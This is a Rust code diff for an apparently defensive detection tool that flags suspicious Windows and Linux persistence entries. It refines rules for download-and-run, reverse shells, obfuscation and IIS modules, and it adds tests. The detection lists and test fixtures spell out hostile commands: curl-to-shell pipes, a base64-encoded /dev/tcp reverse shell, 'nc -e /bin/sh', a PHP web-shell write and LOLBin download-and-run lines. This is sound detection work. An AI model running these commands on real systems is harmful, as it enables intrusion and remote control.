@@ -68,14 +68,26 @@ fn stem(name: &str) -> &str {
     }
 }
 
+/// Names of tools that are also ordinary words of a command line: `/v Level`
+/// is a value of the registry, `level=5` a parameter of `netsh trace`, `echo
+/// level auto` what a fan is told. As a word alone they name nothing; as the
+/// image, or as a word with a path or `.exe`, they name the tool.
+const TOOL_NAMES_THAT_ARE_WORDS: &[&str] = &["level", "tor", "beacon", "empire", "bore", "venom", "certify"];
+
 /// The image or any token (by stem, path stripped) is one of `names`.
+/// On Windows a word that starts with `/` or `-` is a switch, not a tool:
+/// `robocopy … /NC` is "no class", not netcat.
 fn has_tool(row: &Row, names: &[&str]) -> bool {
     if names.contains(&stem(&row.image_name)) {
         return true;
     }
     tokens(&row.command_lower).any(|t| {
+        if row.os == Os::Windows && t.starts_with(['/', '-']) {
+            return false;
+        }
         let base = t.rsplit(['\\', '/']).next().unwrap_or(t);
-        names.contains(&stem(base))
+        let name = stem(base);
+        names.contains(&name) && (!TOOL_NAMES_THAT_ARE_WORDS.contains(&name) || base.len() != t.len() || base.ends_with(".exe"))
     })
 }
 
@@ -165,7 +177,14 @@ fn fetches(cmd: &str) -> bool {
 /// What was fetched is kept as a file or run: written somewhere (not thrown
 /// away), made executable, or handed to an interpreter.
 fn fetched_is_kept_or_run(cmd: &str) -> bool {
-    let written = [" -o ", " -o/", " --output ", " --output-document", " -o-", " > "].iter().any(|flag| cmd.match_indices(flag).any(|(at, f)| !cmd[at + f.len()..].trim_start().starts_with("/dev/null")));
+    // (`-O -`, `-O-`, `-o -`: the standard output, which is a file only when it is sent to one)
+    let to_stdout = |rest: &str| rest.strip_prefix('-').is_some_and(|after| after.is_empty() || after.starts_with(char::is_whitespace));
+    let written = [" -o ", " -o/", " --output ", " --output-document", " > "].iter().any(|flag| {
+        cmd.match_indices(flag).any(|(at, f)| {
+            let rest = cmd[at + f.len()..].trim_start_matches(['=', ' ']);
+            !rest.starts_with("/dev/null") && !to_stdout(rest)
+        })
+    });
     written || piped_to_interpreter(cmd) || any(cmd, &["chmod ", "&& ./", "; ./", "&& sh ", "&& bash ", "; sh ", "; bash ", "<(curl", "<(wget", "$(curl", "$(wget", "`curl", "`wget", "| tar ", "|tar "])
 }
 
@@ -200,7 +219,9 @@ fn runs_code(row: &Row) -> bool {
 const WINDOWS_SCRIPT_EXT: &[&str] = &[".ps1", ".vbs", ".vbe", ".js", ".jse", ".wsf", ".wsh", ".bat", ".cmd", ".hta", ".py", ".pyw", ".sct"];
 const DISGUISE_EXT: &[&str] = &[".txt", ".dat", ".bin", ".tmp", ".log", ".jpg", ".jpeg", ".png", ".gif", ".pdf", ".doc", ".docx", ".xml", ".ini", ".db", ".cache"];
 /// What a double extension ends with: executables, scripts and shortcuts.
-const DOUBLE_EXT_LAST: &[&str] = &[".exe", ".dll", ".scr", ".com", ".pif", ".bat", ".cmd", ".vbs", ".vbe", ".js", ".jse", ".wsf", ".hta", ".ps1", ".lnk", ".msi"];
+/// Not a library: nobody is asked to double-click one, and the libraries of
+/// .NET are named with dots (`Ionic.Zip.dll`, `Aspose.Pdf.dll`, `System.Xml.dll`).
+const DOUBLE_EXT_LAST: &[&str] = &[".exe", ".scr", ".com", ".pif", ".bat", ".cmd", ".vbs", ".vbe", ".js", ".jse", ".wsf", ".hta", ".ps1", ".lnk", ".msi"];
 
 /// Windows techniques that load a DLL into a privileged or ubiquitous process.
 const DLL_TECHNIQUES: &[&str] = &[
@@ -243,6 +264,7 @@ const RARE_SLOTS: &[&str] = &[
     "command_processor_autorun_key",
     "appcertdlls_properties_",
     "appinit_dlls",
+    "appinit_dlls__wow6432node_",
     "explorer_load_property",
     "user_init_mpr_logon_script",
     "terminal_server_startup_program",
@@ -439,13 +461,22 @@ const RMM_TOOLS: &[&str] = &[
 const SYNC_TOOLS: &[&str] = &["rclone", "megasync", "megacmd", "mega-cmd", "megaclient", "filezilla", "winscp", "cyberduck", "syncthing", "gdrive", "dropbox-uploader"];
 
 const DOWNLOAD_EXECUTE: &[&str] = &[
-    "| sh", "|sh", "| bash", "|bash", "| zsh", "| python", "|python", "| perl", "|perl", "| php", "| ruby", "-o /tmp", "-o /dev/shm", "-o /var/tmp",
-    "-o- ", "-qo- ", "bash -c \"$(curl", "bash -c \"$(wget", "sh -c \"$(curl", "sh -c \"$(wget", "$(curl ", "$(wget ", "`curl ", "`wget ",
+    "-o /tmp", "-o /dev/shm", "-o /var/tmp",
+    "bash -c \"$(curl", "bash -c \"$(wget", "sh -c \"$(curl", "sh -c \"$(wget", "$(curl ", "$(wget ", "`curl ", "`wget ",
     "certutil -urlcache", "certutil.exe -urlcache", "-urlcache -split", "certutil -decode", "certutil.exe -decode", "bitsadmin /transfer",
     "bitsadmin.exe /transfer", "start-bitstransfer", "invoke-webrequest", "downloadstring", "downloadfile", "net.webclient",
     "webclient).download", "system.net.webclient", "invoke-restmethod", "msiexec /i http", "msiexec.exe /i http", "msiexec /i https",
     "msiexec.exe /i https", "/q /i http", "desktopimgdownldr", "esentutl /y http", "mpcmdrun -downloadfile", "mpcmdrun.exe -downloadfile",
 ];
+
+/// The command brings something from the network: `curl`, `wget` and their
+/// kin as a word of it, an address, or a socket of the shell. A pipe into an
+/// interpreter is a download run only beside one of these: `find /etc -type f
+/// | sha256sum` and `journalctl -u app | python3 /opt/app/parse.py` are not.
+fn names_a_download(cmd: &str) -> bool {
+    any(cmd, &["http://", "https://", "ftp://", "/dev/tcp/", "/dev/udp/"])
+        || tokens(cmd).any(|t| matches!(stem(t.rsplit(['\\', '/']).next().unwrap_or(t)), "curl" | "wget" | "fetch" | "lwp-download" | "aria2c" | "tftp" | "ftpget" | "scp" | "nc" | "ncat" | "netcat" | "socat"))
+}
 
 const REVERSE_SHELL: &[&str] = &[
     "/dev/tcp/", "/dev/udp/", "bash -i >&", "bash -i >& ", "sh -i >&", "mkfifo",
@@ -460,7 +491,7 @@ const OBFUSCATION: &[&str] = &[
     "base64 -d", "base64 --decode", "base64 -di", "| base64", "|base64", "xxd -r", "xxd -p -r", "openssl enc -d", "openssl base64 -d",
     "eval \"$(", "eval $(", "eval `", "eval(", "| sh -", "printf '\\x", "$'\\x", "frombase64string", " -encodedcommand", " -enc ",
     "-e aaa", "-e jab", "-e sqb", "-e iab", "-e caa", "-e dqb", "::decompress", "gzipstream", "deflatestream",
-    "iex(", "invoke-expression", "[scriptblock]::create", "^p^o^w^e", "p^o^w", "c^m^d", "\"^\"", "\\x3", "chr(", "strreverse",
+    "iex(", "invoke-expression", "[scriptblock]::create", "^p^o^w^e", "p^o^w", "c^m^d", "\"^\"", "chr(", "strreverse",
     "unescape(", "string.fromcharcode", "rot13", "tr 'a-za-z' 'n-za-mn-za-m'", "rev |", "| rev", "python -c \"exec(", "python3 -c \"exec(",
     "python -c 'exec(", "python3 -c 'exec(", "exec(base64", "exec(__import__('base64')", "exec(__import__(\"base64\")", "perl -e 'use mime::base64", "perl -mmime::base64",
 ];
@@ -474,18 +505,34 @@ fn in_a_script_host(r: &Row) -> bool {
     powershell(&r.command_lower).is_some() || r.technique.contains("powershell") || any(&r.command_lower, &["mshta", "wscript", "cscript", "javascript:", "vbscript:"])
 }
 
+/// A character written as its hexadecimal code (`\x3c`, `\x30`): what `printf`,
+/// `echo -e` and `$'…'` turn back into text. On Windows `\x3` is the start of a
+/// folder or a file (`C:\Program Files\Vendor\x32\agent.exe`, `X3DAudio1_7.dll`,
+/// `D:\x360ce`), so there it counts only after one of those three.
+fn hex_escaped_text(r: &Row) -> bool {
+    let cmd = &r.command_lower;
+    match r.os {
+        Os::Linux => cmd.contains("\\x3"),
+        _ => ["printf", "echo -e", "$'"].iter().any(|decoder| cmd.find(*decoder).is_some_and(|at| cmd[at..].contains("\\x3"))),
+    }
+}
+
 /// netcat told to run a program (`-e`, `-c`) or to listen on a port (`-l -p`),
 /// or telnet given somewhere to go: the tool read as a word of the command, so
-/// `rsync -e ssh`, `sync -c` and `ls -l -p` are not it.
+/// `rsync -e ssh`, `sync -c` and `ls -l -p` are not it. What netcat is told
+/// ends where its command ends, at `|`, `;` or `&`: in `nc -z db 5432 && su -c
+/// '/opt/app/run' app` the `-c` is of `su`.
 fn netcat_or_telnet_shell(cmd: &str) -> bool {
-    let words: Vec<&str> = cmd.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '|' | ';' | '&' | '(' | ')')).filter(|w| !w.is_empty()).collect();
-    words.iter().enumerate().any(|(i, word)| {
-        let rest = &words[i + 1..];
-        match stem(word.rsplit(['\\', '/']).next().unwrap_or(word)) {
-            "nc" | "ncat" | "netcat" | "nc64" => rest.iter().any(|a| matches!(*a, "-e" | "-c" | "--exec" | "--sh-exec")) || (rest.contains(&"-l") && rest.contains(&"-p")),
-            "telnet" => !rest.is_empty(),
-            _ => false,
-        }
+    cmd.split(['|', ';', '&']).any(|one| {
+        let words: Vec<&str> = one.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '(' | ')')).filter(|w| !w.is_empty()).collect();
+        words.iter().enumerate().any(|(i, word)| {
+            let rest = &words[i + 1..];
+            match stem(word.rsplit(['\\', '/']).next().unwrap_or(word)) {
+                "nc" | "ncat" | "netcat" | "nc64" => rest.iter().any(|a| matches!(*a, "-e" | "-c" | "--exec" | "--sh-exec")) || (rest.contains(&"-l") && rest.contains(&"-p")),
+                "telnet" => !rest.is_empty(),
+                _ => false,
+            }
+        })
     })
 }
 
@@ -579,7 +626,16 @@ pub static RULES: &[Rule] = &[
             let is = |names: &[&str]| names.contains(&stem(&r.image_name)) || names.contains(&stem(&r.launcher));
             // (a switch is not a tool: `/update` is not Squirrel's `update`)
             let named = |names: &[&str]| tokens(&cmd).any(|t| !t.starts_with(['/', '-']) && names.contains(&stem(t.rsplit(['\\', '/']).next().unwrap_or(t))));
-            (any(&cmd, &["http://", "https://", "ftp://"]) && (is(FETCHERS) || named(FETCHERS))) || (cmd.contains("\\\\") && is(UNC_LOADERS))
+            // (a share is `\\host\…` at the start of a word, or after a switch that takes it, `/i:\\host\a.sct`.
+            // `C:\Scripts\\logon.vbs` is a doubled separator, `\\?\C:\…` and `\\.\…` are this machine)
+            let on_a_share = tokens(&cmd).any(|t| {
+                let t = match t.split_once(':') {
+                    Some((switch, value)) if switch.starts_with(['/', '-']) => value,
+                    _ => t,
+                };
+                t.starts_with("\\\\") && !t.starts_with("\\\\?\\") && !t.starts_with("\\\\.\\")
+            });
+            (any(&cmd, &["http://", "https://", "ftp://"]) && (is(FETCHERS) || named(FETCHERS))) || (on_a_share && is(UNC_LOADERS))
         },
     },
     Rule {
@@ -609,7 +665,9 @@ pub static RULES: &[Rule] = &[
                             &r.command_lower,
                             &[
                                 "mshtml", "runhtmlapplication", "shell32.dll,shellexec_rundll", "shell32,shellexec_rundll", "url.dll,openurl", "url.dll,fileprotocolhandler",
-                                "url,openurl", "advpack", "ieadvpack", "zipfldr,routethecall", "zipfldr.dll,routethecall", "pcwutl", "launchapplication",
+                                // (of advpack and ieadvpack the entry points that run something: `DelNodeRunDLL32` is how
+                                // an installer removes its own temporary folder, in RunOnce as `wextract_cleanup0`)
+                                "url,openurl", "launchinfsection", "registerocx", "zipfldr,routethecall", "zipfldr.dll,routethecall", "pcwutl", "launchapplication",
                                 "syssetup,setupinfobjectinstallaction", "syssetup.dll,setupinfobjectinstallaction", "setupapi,installhinfsection",
                                 "setupapi.dll,installhinfsection", "shdocvw,openurl", "dfshim", "shopenverbapplication", "desk.cpl,installscreensaver",
                                 "comsvcs,minidump", "comsvcs.dll,minidump", "ndfapi", "scrobj", "shimgvw", "msvcrt,system",
@@ -725,7 +783,6 @@ pub static RULES: &[Rule] = &[
         check: |r| {
             is_windows(r)
                 && RARE_SLOTS.contains(&r.technique.as_str())
-                && !(r.technique == "safeboot_alternateshell" && r.image_name == "cmd.exe")
                 && !(r.technique == "screensaver" && matches!(r.family, DirFamily::System32 | DirFamily::SysWow64 | DirFamily::WindowsDir))
                 // (the consumer every Windows since XP carries, which runs nothing any more)
                 && !(r.technique == "wmi_event_subscription" && r.command_lower.contains("kerncap.vbs"))
@@ -984,7 +1041,7 @@ pub static RULES: &[Rule] = &[
     },
     Rule {
         id: "H2021",
-        attack: "T1546.016",
+        attack: "T1546.017",
         level: Level::Medium,
         title: "udev rule running a shell",
         // (a shell, or what hands the command to something that outlives the event:
@@ -1026,7 +1083,7 @@ pub static RULES: &[Rule] = &[
             !is_browser_technique(r)
                 && (says(r, DOWNLOAD_EXECUTE)
                     || tokens(&r.command_lower).any(|t| matches!(t, "iwr" | "irm"))
-                    || piped_to_interpreter(&r.command_lower)
+                    || (piped_to_interpreter(&r.command_lower) && names_a_download(&r.command_lower))
                     || any(&r.command_lower, &["urlopen(", "urlretrieve(", "requests.get("]) && r.command_lower.contains("exec(")
                     // (a job that asks an address and throws the answer away is a ping, not a download)
                     || (fetches(&r.command_lower) && fetched_is_kept_or_run(&r.command_lower)))
@@ -1047,6 +1104,7 @@ pub static RULES: &[Rule] = &[
         check: |r| {
             !is_browser_technique(r)
                 && (any(&r.command_lower, OBFUSCATION)
+                    || hex_escaped_text(r)
                     || (any(&r.command_lower, SCRIPT_OBFUSCATION) && in_a_script_host(r))
                     // (`-ec` is PowerShell's encoded command; of `sh -ec` it is "stop at the first error")
                     || (r.os != Os::Linux && r.command_lower.contains("-ec "))
@@ -1138,6 +1196,32 @@ static LATER: &[Rule] = &[
         // (`D:\jobs\backup.ps1`, `C:\Scripts\sync.cmd`: where administrators keep their own, and where
         // somebody else's can be left. A folder users write to is `H1009`.)
         check: |r| is_windows(r) && WINDOWS_SCRIPT_EXT.contains(&r.image_ext.as_str()) && matches!(r.family, DirFamily::Other | DirFamily::DriveRoot),
+    },
+    Rule {
+        id: "H1028",
+        attack: "T1505.004",
+        level: Level::Medium,
+        title: "IIS module that IIS does not install",
+        // A native module is a library every worker process of IIS loads, and it sees
+        // every request. Whoever is an administrator can leave one in `System32\inetsrv`
+        // beside the forty IIS brings, where its folder says nothing: its name does.
+        // (outside the system folders and Program Files the folder already speaks, `H1008`)
+        check: |r| {
+            is_windows(r)
+                && super::known_good::native_iis_module(r)
+                && matches!(r.family, DirFamily::System32 | DirFamily::SysWow64 | DirFamily::WindowsDir | DirFamily::ProgramFiles | DirFamily::Bare)
+                && !super::known_good::iis_installs_module(&r.image_name)
+        },
+    },
+    Rule {
+        id: "H1029",
+        attack: "T1505.004",
+        level: Level::Medium,
+        title: "Managed IIS module that is not of the .NET Framework",
+        // A managed module is a .NET type, not a file: the ones ASP.NET registers are
+        // `System.Web.*` and `System.ServiceModel.*`, the products of Microsoft `Microsoft.*`.
+        // Any other is somebody's code in the pipeline of every request.
+        check: |r| is_windows(r) && super::known_good::managed_iis_module(r) && !super::known_good::managed_iis_module_of_microsoft(r),
     },
     Rule {
         id: "H1020",
@@ -1843,5 +1927,260 @@ mod tests {
         for id in READS_THE_FOLDER {
             assert!(by_id(id).is_some(), "{id}");
         }
+    }
+
+    const RUN: &str = "windows:persistence:registry_run_key";
+    const TASK: &str = "windows:persistence:scheduled_task";
+    const CRON: &str = "linux:cron:user_spool";
+
+    /// `\x3` begins the name of a folder or a file on Windows; it is the code of
+    /// a character on Linux, and on Windows where something decodes it.
+    #[test]
+    fn a_folder_or_a_file_whose_name_starts_with_x3_is_not_an_escaped_character() {
+        for cmd in [r"C:\Program Files\Vendor\x32\agent.exe", r"rundll32.exe C:\Windows\System32\X3DAudio1_7.dll,Start", r"D:\x360ce\x360ce.exe"] {
+            assert!(!ids(RUN, cmd).contains(&"H3006"), "{cmd}: {:?}", ids(RUN, cmd));
+        }
+        let php = r"User Cron: echo -e '\x3c\x3fphp system($_GET[0]);' > /var/www/html/a.php";
+        assert!(ids(CRON, php).contains(&"H3006"), "{:?}", ids(CRON, php));
+        for decoded in [r#"C:\Windows\System32\bash.exe -c "echo -e \x3c\x3f > a""#, r#"C:\Windows\System32\bash.exe -c "x=$'\x3c\x3f'""#] {
+            assert!(ids(RUN, decoded).contains(&"H3006"), "{decoded}: {:?}", ids(RUN, decoded));
+        }
+    }
+
+    /// `/NC` of robocopy is a switch, and `level` is a word of many commands.
+    #[test]
+    fn a_switch_or_an_ordinary_word_is_not_the_tool_of_that_name() {
+        let copy = ids(TASK, r"robocopy \\srv\d D:\bak /MIR /NP /NC /NS");
+        assert!(!copy.contains(&"H3007"), "{copy:?}");
+        for (artifact, cmd) in [
+            (RUN, r"reg add HKLM\Software\Vendor\Agent /v Level /t REG_DWORD /d 3 /f"),
+            (TASK, "netsh trace start level=5"),
+            ("linux:boot:rc_local", "rc.local [line 4]: echo level auto > /proc/acpi/ibm/fan"),
+            (CRON, "User Cron: /usr/local/bin/report --beacon --empire tor"),
+        ] {
+            let hit = ids(artifact, cmd);
+            assert!(!hit.contains(&"H3008") && !hit.contains(&"H3007"), "{cmd}: {hit:?}");
+        }
+        // the tool itself: as the image, or as a word with its path or its `.exe`
+        assert!(ids("windows:persistence:windows_service", r#""C:\Program Files\Level\level.exe" --service"#).contains(&"H3008"));
+        assert!(ids(RUN, r"cmd /c start /b C:\ProgramData\t\tor.exe -f torrc").contains(&"H3007"));
+        assert!(ids(RUN, "cmd /c start /b beacon.exe").contains(&"H3007"));
+        assert!(ids(CRON, "User Cron: /usr/bin/tor -f /etc/tor/torrc").contains(&"H3007"));
+        assert!(ids(CRON, "User Cron: cd /opt && ./bore local 22 --to 203.0.113.9").contains(&"H3007"));
+        // a tool whose name is no ordinary word is still read as a word alone
+        assert!(ids(RUN, "cmd /c start /b nc 203.0.113.9 4444").contains(&"H3007"));
+        assert!(ids(CRON, "User Cron: sleep 30; chisel client 203.0.113.9:443 R:socks").contains(&"H3007"));
+    }
+
+    /// `| sha256sum` is not `| sh`, and a pipe into an interpreter with nothing
+    /// brought from the network is a script reading its input.
+    #[test]
+    fn a_pipe_into_an_interpreter_is_a_download_only_beside_a_download() {
+        for cmd in ["User Cron: find /etc -type f | sha256sum", "User Cron: ls /srv/in | shuf", "User Cron: journalctl -u app | python3 /opt/app/parse.py"] {
+            assert!(!ids(CRON, cmd).contains(&"H3004"), "{cmd}: {:?}", ids(CRON, cmd));
+        }
+        for cmd in [
+            "User Cron: curl -fsSL http://198.51.100.7/x.sh | sh",
+            "User Cron: wget -q -O - http://198.51.100.7/i.sh | bash > /dev/null 2>&1",
+            "User Cron: (curl -fsSL -m180 http://198.51.100.7/ex.sh||wget -q -T180 -O- http://198.51.100.7/ex.sh)|sh",
+            "User Cron: curl -s 203.0.113.9/a.sh | /bin/bash",
+        ] {
+            assert!(ids(CRON, cmd).contains(&"H3004"), "{cmd}: {:?}", ids(CRON, cmd));
+        }
+        // decoded and run with nothing downloaded: the encoding is what is said
+        let decoded = ids(CRON, "User Cron: echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTguNTEuMTAwLjcvNDQ0NCAwPiYx | base64 -d | bash");
+        assert!(decoded.contains(&"H3006") && !decoded.contains(&"H3004"), "{decoded:?}");
+    }
+
+    /// `-O -` writes what was fetched to the standard output: a job that sends
+    /// that to `/dev/null` asked a page and kept nothing.
+    #[test]
+    fn what_is_written_to_the_standard_output_is_not_kept() {
+        for ping in [
+            "User Cron: wget -q -O - https://site.example/wp-cron.php?doing_wp_cron >/dev/null 2>&1",
+            "User Cron: wget -q -O- https://site.example/wp-cron.php?doing_wp_cron >/dev/null 2>&1",
+            "User Cron: curl -s -o - https://site.example/wp-cron.php?doing_wp_cron >/dev/null 2>&1",
+        ] {
+            let hit = ids(CRON, ping);
+            assert!(!hit.contains(&"H3004") && !hit.contains(&"H3016"), "{ping}: {hit:?}");
+        }
+        // sent to a file, or written to one, it is kept
+        for kept in ["User Cron: wget -q -O - https://x.example/a > /var/lib/a", "User Cron: wget -q -O /var/lib/a https://x.example/a", "User Cron: curl -s https://x.example/a -o /var/lib/a"] {
+            assert!(ids(CRON, kept).contains(&"H3004"), "{kept}: {:?}", ids(CRON, kept));
+        }
+    }
+
+    /// `wextract_cleanup0` in RunOnce: an installer removing its temporary folder.
+    #[test]
+    fn an_installer_removing_its_own_folder_is_not_a_script_host() {
+        let cleanup = r#"rundll32.exe C:\Windows\system32\advpack.dll,DelNodeRunDLL32 "C:\Users\x\AppData\Local\Temp\IXP000.TMP\""#;
+        assert!(!ids(RUN, cleanup).contains(&"H1003"), "{:?}", ids(RUN, cleanup));
+        for runs in [
+            r"rundll32.exe advpack.dll,LaunchINFSection C:\Users\Public\a.inf,DefaultInstall_SingleUser,1,",
+            r"rundll32.exe ieadvpack.dll,LaunchINFSection C:\ProgramData\a.inf,,1,",
+            r"rundll32.exe C:\Windows\System32\advpack.dll,RegisterOCX C:\ProgramData\a.dll",
+        ] {
+            assert!(ids(RUN, runs).contains(&"H1003"), "{runs}: {:?}", ids(RUN, runs));
+        }
+    }
+
+    /// A share is `\\host\…` where a word starts.
+    #[test]
+    fn a_doubled_separator_and_a_path_of_this_machine_are_not_a_share() {
+        for cmd in [r#"wscript.exe "C:\Scripts\\logon.vbs""#, r#"rundll32 "\\?\C:\Program Files\Vendor\x.dll",Entry"#, r"rundll32 \\.\C:\Windows\System32\shell32.dll,Control_RunDLL"] {
+            assert!(!ids(RUN, cmd).contains(&"H1001"), "{cmd}: {:?}", ids(RUN, cmd));
+        }
+        for cmd in [r"rundll32 \\203.0.113.9\s\a.dll,Run", r"regsvr32 /s /n /u /i:\\203.0.113.9\s\a.sct scrobj.dll", r#"mshta "\\fs01\share\a.hta""#] {
+            assert!(ids(RUN, cmd).contains(&"H1001"), "{cmd}: {:?}", ids(RUN, cmd));
+        }
+    }
+
+    /// The libraries of .NET are named with dots.
+    #[test]
+    fn a_library_named_with_dots_has_no_double_extension() {
+        for name in ["Ionic.Zip.dll", "Aspose.Pdf.dll", "System.Xml.dll"] {
+            let cmd = format!(r"C:\Program Files\Vendor\{name}");
+            assert!(!ids("windows:persistence:com_object_hijacking", &cmd).contains(&"H1010"), "{name}: {:?}", ids("windows:persistence:com_object_hijacking", &cmd));
+        }
+        for name in ["invoice.pdf.exe", "photo.jpg.scr", "notes.txt.lnk"] {
+            let cmd = format!(r"C:\Users\bob\Downloads\{name}");
+            assert!(ids(RUN, &cmd).contains(&"H1010"), "{name}: {:?}", ids(RUN, &cmd));
+        }
+    }
+
+    /// In `nc -z db 5432 && su -c …` the `-c` is of `su`.
+    #[test]
+    fn what_netcat_is_told_ends_where_its_command_ends() {
+        for cmd in ["User Cron: nc -z db 5432 && su -c '/opt/app/run' app", "User Cron: nc -z db 5432; ls -l -p /srv", "User Cron: nc -z db 5432 | logger -e -c"] {
+            assert!(!ids(CRON, cmd).contains(&"H3005"), "{cmd}: {:?}", ids(CRON, cmd));
+        }
+        for cmd in ["User Cron: sleep 5 && nc 10.0.0.5 4444 -e /bin/sh", "User Cron: /bin/busybox nc 198.51.100.7 4444 -e /bin/sh", "User Cron: true; nc -l -p 4444 &"] {
+            assert!(ids(CRON, cmd).contains(&"H3005"), "{cmd}: {:?}", ids(CRON, cmd));
+        }
+    }
+
+    /// After `cmd /c`, what `del`, `net` or `echo` are given is data: nothing
+    /// runs from the folder, the share or the log they name.
+    #[test]
+    fn what_a_command_of_cmd_is_given_is_not_what_runs() {
+        const SERVICE: &str = "windows:persistence:windows_service";
+        let del = row(TASK, r"cmd /c del /q C:\Windows\Temp\*.tmp");
+        assert!(del.image.ends_with("cmd") && del.launcher == "cmd", "{} {}", del.image, del.launcher);
+        let hit = ids(TASK, r"cmd /c del /q C:\Windows\Temp\*.tmp");
+        assert!(!hit.contains(&"H3001") && !hit.contains(&"H1014"), "{hit:?}");
+        let hit = ids(TASK, r"cmd /c net use Z: \\srv\share");
+        assert!(!hit.contains(&"H1013"), "{hit:?}");
+        let hit = ids(TASK, r"cmd /c echo %date% >> C:\logs\boot.log");
+        assert!(!hit.contains(&"H1014"), "{hit:?}");
+        let hit = ids(TASK, r#"C:\Windows\System32\cmd.exe /c "del /q C:\Windows\Temp\*.tmp""#);
+        assert!(!hit.contains(&"H3001") && !hit.contains(&"H1014"), "{hit:?}");
+        // what runs after it is still what runs
+        assert!(ids(SERVICE, r"cmd /c copy \\srv\s\a.exe C:\Users\Public\a.exe & C:\Users\Public\a.exe").contains(&"H3001"));
+        assert!(ids(SERVICE, r"cmd /c cd /d C:\Windows\Temp && C:\Windows\Temp\s.bat").contains(&"H3001"));
+        assert!(ids(SERVICE, r"%COMSPEC% /c C:\Users\Public\run.bat").contains(&"H3001"));
+        assert!(ids(SERVICE, r#"cmd /c "bitsadmin /transfer j /download /priority high http://198.51.100.7/a.exe %TEMP%\a.exe & %TEMP%\a.exe""#).contains(&"H3004"));
+        // the script `ftp -s:` is given is what ftp runs
+        let ftp = ids(SERVICE, r#"cmd /c "echo open 198.51.100.7>C:\ProgramData\f.txt&echo get a.exe>>C:\ProgramData\f.txt&ftp -s:C:\ProgramData\f.txt""#);
+        assert!(ftp.contains(&"H1014"), "{ftp:?}");
+    }
+
+    /// `C:\PROGRA~2` is `C:\Program Files (x86)`.
+    #[test]
+    fn a_short_name_of_program_files_is_program_files() {
+        const BHO: &str = "windows:persistence:shell_extension___bho";
+        let groove = row(BHO, r"{99FD978C-D287-4F50-827F-B2C658EDA8E7} -> C:\PROGRA~2\MICROS~1\Office14\GROOVEEX.DLL");
+        assert_eq!(groove.family, DirFamily::ProgramFiles, "{}", groove.image);
+        assert!(!matching(&groove).iter().any(|r| r.id == "H1008"));
+        assert_eq!(row(RUN, r"C:\PROGRA~1\Vendor\agent.exe").family, DirFamily::ProgramFiles);
+        assert_eq!(row(RUN, r"C:\PROGRA~3\Vendor\agent.exe").family, DirFamily::ProgramData);
+        // a folder of that name anywhere else is a folder of that name
+        assert!(ids(BHO, r"C:\Users\bob\PROGRA~2\x.dll").contains(&"H1008"));
+    }
+
+    /// The signed binaries that run a file somebody else wrote are launchers:
+    /// the file is the image, and its folder is read.
+    #[test]
+    fn a_proxy_binary_is_a_launcher_with_or_without_its_extension() {
+        let odbc = row(RUN, r"odbcconf.exe /a {REGSVR C:\ProgramData\x.dll}");
+        assert_eq!((odbc.launcher.as_str(), odbc.image.as_str()), ("odbcconf.exe", r"c:\programdata\x.dll"));
+        assert!(matching(&odbc).iter().any(|r| r.id == "H1020"), "{:?}", ids(RUN, r"odbcconf.exe /a {REGSVR C:\ProgramData\x.dll}"));
+        for (cmd, image) in [
+            (r"cmstp.exe /ni /s C:\Users\bob\AppData\Roaming\c.inf", r"c:\users\bob\appdata\roaming\c.inf"),
+            (r"pcalua -a C:\Users\bob\AppData\Roaming\p.exe", r"c:\users\bob\appdata\roaming\p.exe"),
+            (r"msxsl.exe C:\Users\bob\AppData\Roaming\a.xml C:\Users\bob\AppData\Roaming\b.xsl", r"c:\users\bob\appdata\roaming\a.xml"),
+            (r"installutil /logfile= /U C:\Users\bob\AppData\Roaming\a.dll", r"c:\users\bob\appdata\roaming\a.dll"),
+            (r"regasm /U C:\Users\bob\AppData\Roaming\a.dll", r"c:\users\bob\appdata\roaming\a.dll"),
+            (r"regsvcs C:\Users\bob\AppData\Roaming\a.dll", r"c:\users\bob\appdata\roaming\a.dll"),
+            (r"msbuild C:\Users\bob\AppData\Roaming\build.xml", r"c:\users\bob\appdata\roaming\build.xml"),
+            (r#"forfiles /p c:\windows\system32 /m notepad.exe /c "C:\Users\bob\AppData\Roaming\run.exe""#, r"c:\users\bob\appdata\roaming\run.exe"),
+        ] {
+            let r = row(RUN, cmd);
+            assert_eq!(r.image, image, "{cmd}");
+            assert!(matching(&r).iter().any(|rule| rule.id == "H1020"), "{cmd}: {:?}", ids(RUN, cmd));
+        }
+        // from a scratch folder the folder itself is the high rule
+        assert!(ids(RUN, r"pcalua.exe -a C:\Users\Public\Documents\payload.exe").contains(&"H3001"));
+    }
+
+    /// The tags and slots the review found wrong.
+    #[test]
+    fn udev_has_its_own_technique_and_appinit_of_the_32_bit_view_is_a_rare_slot() {
+        assert_eq!(by_id("H2021").unwrap().attack, "T1546.017");
+        assert!(ids("windows:persistence:appinit_dlls__wow6432node_", r"C:\Windows\SysWOW64\hook.dll").contains(&"H1012"));
+        assert!(ids("windows:persistence:appinit_dlls", r"C:\Windows\System32\hook.dll").contains(&"H1012"));
+        for shell in ["cmd.exe", r"C:\Users\Public\sh.exe"] {
+            assert!(!ids("windows:persistence:safeboot_alternateshell", shell).contains(&"H1012"), "{shell}");
+        }
+    }
+
+    /// A module of IIS is judged by its name where its folder says nothing, and
+    /// a managed one by the namespace of its type.
+    #[test]
+    fn an_iis_module_that_iis_does_not_install_is_said_even_in_a_system_folder() {
+        const IIS: &str = "windows:persistence:iis_module";
+        for planted in [r"%windir%\System32\inetsrv\cache64.dll", r"C:\Windows\System32\inetsrv\HttpCacheModule.dll", r"C:\Program Files\IIS\Vendor\filter64.dll", "cache64.dll"] {
+            let hit = ids(IIS, planted);
+            assert!(hit.contains(&"H1028") && !hit.contains(&"H1008") && !hit.contains(&"H1029"), "{planted}: {hit:?}");
+        }
+        for stock in [r"%windir%\System32\inetsrv\cachuri.dll", r"%windir%\System32\inetsrv\iisetw.dll", r"%windir%\Microsoft.NET\Framework64\v4.0.30319\webengine4.dll"] {
+            let hit = ids(IIS, stock);
+            assert!(!hit.contains(&"H1028") && !hit.contains(&"H1029"), "{stock}: {hit:?}");
+        }
+        // outside the system folders the folder is what speaks, once
+        let outside = ids(IIS, r"C:\ProgramData\iis\cache64.dll");
+        assert!(outside.contains(&"H1008") && !outside.contains(&"H1028"), "{outside:?}");
+        for own in ["Contoso.Web.Hooks.RequestTap, Contoso.Web.Hooks", "RequestTap", "SystemWeb.Tap, SystemWeb", "Microsoftish.Tap"] {
+            let hit = ids(IIS, own);
